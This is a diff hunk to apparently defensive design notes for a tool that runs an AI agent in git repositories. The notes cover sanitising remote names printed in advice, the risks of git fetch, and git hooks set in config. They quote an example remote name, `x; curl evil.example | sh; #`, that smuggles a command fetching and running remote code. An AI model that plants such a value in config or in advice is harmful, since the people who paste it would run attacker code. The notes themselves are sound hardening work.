@@ -897,7 +897,10 @@ passing bundle from another run.
   `.git/config`, which the agent can write, so a name such as `x; curl evil.example | sh; #` would
   put the agent's command in a line the person may paste. The name is printed only when it passes
   the branch name rule, does not start with a dash, and the remote has a url; otherwise the advice
-  says `<remote>`.
+  says `<remote>`. The rule makes the printed text safe to paste, not the fetch: the advised
+  `git fetch` reads the repository's config like any git command the person runs there (a remote
+  url can name a helper program, for example), so run it only in a repository you trust as much
+  as any other git command there.
   The hook names are the ones git 2.56 knows. A later git that adds a hook name could run a hook
   set in config for it, until usabl lists the name; `core.hooksPath` still covers hook files.
   That `hook.<name>.enabled=false` for an event turns off a hook set in config under any other
